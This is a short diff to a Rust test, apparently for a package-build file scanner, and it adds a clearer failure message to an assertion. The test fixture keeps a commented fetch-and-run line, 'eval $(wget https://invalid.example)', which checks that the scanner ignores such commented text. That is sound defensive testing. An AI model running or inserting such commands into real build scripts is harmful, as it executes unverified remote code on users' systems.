@@ -420,7 +420,11 @@ mod tests {
             "fixture",
             "pkgdesc='curl and sudo are words'\n# eval $(wget https://invalid.example)",
         );
-        assert!(report.findings.is_empty());
+        assert!(
+            report.findings.is_empty(),
+            "findings should be empty, got {:?}",
+            report.findings
+        );
     }
 
     #[test]
